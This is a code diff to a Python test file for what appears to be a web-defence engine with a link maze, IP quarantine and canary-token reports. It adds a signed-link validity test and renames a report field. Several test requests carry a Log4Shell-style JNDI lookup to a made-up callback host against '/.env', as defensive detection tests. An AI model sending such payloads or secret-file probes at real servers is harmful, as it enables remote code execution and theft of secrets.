@@ -297,6 +297,38 @@ class TestWhoGetsAPage(unittest.TestCase):
         foreign, _, _ = engine(seed="another-seed-0123456789abcdef")
         self.assertIsNone(get(foreign, link))
 
+    def test_a_worker_without_the_quarantine_needs_signature_address_and_age_together(self):
+        b, tb, rb = engine()
+        prefix = rb["prefix"]
+
+        def fresh(**over):
+            over.setdefault("t", V["wall"])
+            return prefix + token(b, 1, 0, **over)
+
+        good = fresh()
+        # Signed here for this address a moment ago, but one character of the signature differs.
+        self.assertIsNone(get(b, good[:-1] + ("1" if good.endswith("0") else "0")))
+        # Signed by an engine with another seed, for this address, a moment ago.
+        self.assertIsNone(get(b, prefix + token(Shield(seed="another-seed-0123456789abcdef"), 1, 0, t=V["wall"])))
+        # A valid signature and a moment ago, but signed for another address.
+        self.assertIsNone(get(b, fresh(ip=OTHER)))
+        # A valid signature for this address, but older than a quarantine lasts (the link itself is good for a day).
+        self.assertIsNone(get(b, fresh(t=V["wall"] - 1800)))
+        st = b.stats()
+        self.assertEqual((st["maze"]["served"], st["quarantine"]["ips"], st["blocked"]), (0, 0, 0))
+        # All three fit: a page. The links in it carry the time of the first one, so following them renews nothing.
+        page = get(b, good)
+        self.assertEqual(page[0], 200)
+        inner = [x for x in links_in(page[2], prefix) if x != good]
+        self.assertTrue(inner)
+        tb.s += 2.1
+        self.assertEqual(get(b, inner[0])[0], 200)
+        tb.wall = V["wall"] + 1800
+        for link in inner:
+            self.assertIsNone(get(b, link))
+        self.assertEqual(b.stats()["quarantine"]["ips"], 0)
+        self.assertIsNone(get(b, "/account"))
+
     def test_a_decoy_carries_the_link_only_for_an_address_quarantined_at_that_moment(self):
         s, _, r = engine()
         for i in range(1, 65):
@@ -857,19 +889,19 @@ class TestReports(unittest.TestCase):
         self.assertEqual(c2, V["expect"]["canary"]["second"]["decoy"])
         get(s, "/api/x", OTHER, headers={"authorization": "Bearer " + c2})
         trip = self.sent(h, "canary_trip")[-1]
-        self.assertEqual((trip["ip"], trip["detail"]["orig"], trip["detail"]["ckind"]), (OTHER, V["expect"]["orig"], "decoy"))
+        self.assertEqual((trip["ip"], trip["detail"]["orig"], trip["detail"]["kind"]), (OTHER, V["expect"]["orig"], "decoy"))
         # First form, handed out by another worker: no table, no mark — and no guess.
         get(s, "/api/x", "45.9.0.1", headers={"authorization": "Bearer " + worker.mint_canary(IP, "/.env")})
         trip = self.sent(h, "canary_trip")[-1]
         self.assertEqual(trip["ip"], "45.9.0.1")
         self.assertNotIn("orig", trip["detail"])
-        self.assertNotIn("ckind", trip["detail"])
+        self.assertNotIn("kind", trip["detail"])
         get(s, "/api/x", "45.9.0.2", headers={"x-api-key": s.mint_canary(IP, "dlp")})
         trip = self.sent(h, "canary_trip")[-1]
-        self.assertEqual((trip["detail"]["orig"], trip["detail"]["ckind"], trip["detail"]["kind"]), (V["expect"]["orig"], "dlp", "dlp"))
+        self.assertEqual((trip["detail"]["orig"], trip["detail"]["kind"]), (V["expect"]["orig"], "dlp"))
         get(s, "/api/x", "45.9.0.3", headers={"authorization": "Bearer " + V["expect"]["canary"]["second"]["maze"]})
         trip = self.sent(h, "canary_trip")[-1]
-        self.assertEqual((trip["detail"]["orig"], trip["detail"]["ckind"]), (V["expect"]["orig"], "maze"))
+        self.assertEqual((trip["detail"]["orig"], trip["detail"]["kind"]), (V["expect"]["orig"], "maze"))
         # In a URL, sent by a tool: reported, nobody quarantined. Sent by a browser, or in a cookie: not reported.
         before = s.stats()["quarantine"]["ips"]
         get(s, "/api/x", "45.9.0.4", query="k=" + c2)
@@ -877,7 +909,7 @@ class TestReports(unittest.TestCase):
         get(s, "/api/x", "45.9.0.6", headers={"cookie": "k=" + c2})
         seen = self.sent(h, "canary_seen")
         self.assertEqual([e["ip"] for e in seen], ["45.9.0.4"])
-        self.assertEqual((seen[0]["detail"]["orig"], seen[0]["detail"]["ckind"], seen[0]["detail"]["where"]), (V["expect"]["orig"], "decoy", "url"))
+        self.assertEqual((seen[0]["detail"]["orig"], seen[0]["detail"]["kind"], seen[0]["detail"]["where"]), (V["expect"]["orig"], "decoy", "url"))
         self.assertEqual(s.stats()["quarantine"]["ips"], before)
         # The call-back host of an attack request, only where a rule acted.
         get(s, "/.env", "45.9.0.7", query="x=${jndi:ldap://cb.zz-made-up.example/a}")
@@ -901,7 +933,7 @@ class TestReports(unittest.TestCase):
             get(s, "/api/x", "45.9.0.4", query="k=" + c)
             get(s, "/.env", "45.9.0.7", query="x=${jndi:ldap://cb.zz-made-up.example/a}")
             for e in self.sent(h):
-                for k in ("orig", "ckind", "cb"):
+                for k in ("orig", "cb") + (("kind",) if e["kind"].startswith("canary_") else ()):
                     self.assertNotIn(k, e["detail"])
             self.assertEqual(self.sent(h, "canary_seen"), [])
 
